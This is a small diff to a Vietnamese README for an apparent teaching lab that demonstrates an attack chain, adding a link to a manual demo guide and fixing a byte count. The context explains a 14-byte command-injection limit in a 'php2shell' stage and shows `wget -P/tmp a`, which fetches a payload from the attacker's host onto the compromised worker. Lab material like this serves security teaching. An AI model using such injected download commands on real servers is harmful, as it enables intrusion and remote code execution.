@@ -67,6 +67,9 @@ Hoặc chạy tất cả bằng `./lab-kvm/99-build-all.sh` sau khi đã có ả
 
 ## Chuỗi tấn công
 
+Muốn demo bằng tay trước lớp (gõ từng bước, thấy từng request) thì theo
+`docs/DEMO-THU-CONG.md`. Dưới đây là bản chạy tự động.
+
 ```bash
 # sudo is needed only for the stage-1 bootstrap: the chain downloads its payload
 # with `wget -P/tmp a`, so the attacker must answer on port 80.
@@ -85,7 +88,7 @@ python3 attack/make_report.py            # -> out/SecureCorp_Report.docx
 ### Giới hạn 14 byte của php2shell
 
 Carrier là 15 byte nên lệnh tối đa 14 ký tự. Không đủ để vừa chỉ địa chỉ vừa
-chỉ đích ghi. Vì vậy chuỗi dùng hai lệnh 13 byte:
+chỉ đích ghi. Vì vậy chuỗi dùng hai lệnh 13 và 14 byte:
 
 ```
 wget -P/tmp a      # tải payload về /tmp của tiến trình worker
